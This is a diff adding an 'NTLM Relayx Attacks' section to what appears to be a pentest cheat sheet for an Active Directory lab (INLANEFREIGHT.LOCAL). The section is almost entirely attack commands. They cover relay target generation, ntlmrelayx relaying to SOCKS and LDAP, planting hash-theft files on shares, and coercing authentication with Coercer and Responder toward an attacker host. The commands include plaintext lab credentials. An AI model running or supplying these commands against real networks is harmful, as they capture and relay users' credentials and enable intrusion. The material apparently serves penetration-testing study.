@@ -416,6 +416,44 @@ sudo python3 noPac.py INLANEFREIGHT.LOCAL/forend:Klmcargo2 -dc-ip 172.16.5.5 -dc
 Detect:
 nxc smb ip -u username -p pass -M petitpotam
 ```
+### NTLM Relayx Attacks
+selecting relayx targets
+```
+nxc smb 10.20.x.0/24 --gen-relay-list relayTargets.txt
+```
+Farming hashes
+```
+relay SMB:
+attack host 172.16.117.30:
+ntlmrelayx.py -tf relayTargets.txt -smb2support -socks
+
+python3 ntlm_theft.py -g all -s 172.16.117.30 -f '@myfile'
+put the file in 172.16.117.3
+
+relay the HTTP authentication to LDAP:
+nxc smb 172.16.117.3 -u anonymous -p '' -M drop-sc -o URL=https://172.16.117.30(relayx server)/testing SHARE=smb(write-perm share) FILENAME=@secret
+nxc smb 172.16.117.0/24 -u plaintext$ -p o6@ekK5#rlw2rAe -M webdav
+nxc smb 172.16.117.3 -u anonymous -p '' -M slinky -o SERVER=NOAREALNAME@8008 NAME=important
+
+sudo python3 Responder.py -I ens192
+
+attackhost: ntlmrelayx.py -t ldap://172.16.117.3 -smb2support --no-smb-server --http-port 8008 --no-da --no-acl --no-validate-privs --lootdir ldap_dump
+```
+Authentication Coercion 
+```
+SMB
+Coercer scan -t 172.16.117.50 -u 'plaintext$' -p 'o6@ekK5#rlw2rAe' -d inlanefreight.local -v
+sudo python3 Responder.py -I ens192 -v
+
+Coercer coerce -t 172.16.117.50 -l 172.16.117.30(responder ip) -u 'plaintext$' -p 'o6@ekK5#rlw2rAe' -d inlanefreight.local -v --always-continue
+sudo python3 Responder.py -I ens192 -v
+
+HTTP
+Coercer 1.6
+python3 Coercer.py -t 172.16.117.60 -u 'plaintext$' -p 'o6@ekK5#rlw2rAe' -wh SUPPORTPC2( WebDAV host | Responder's Machine Name) -wp 80 -v
+sudo python3 Responder.py -I ens192 -v
+```
+
 ### Persistence
 #### Golden Tickets(only if we can get password hash of a domain user account called krbtgt)
 >The golden ticket will require us to have access to a Domain Admin's group account or to have compromised the domain controller itself to work as a persistence method
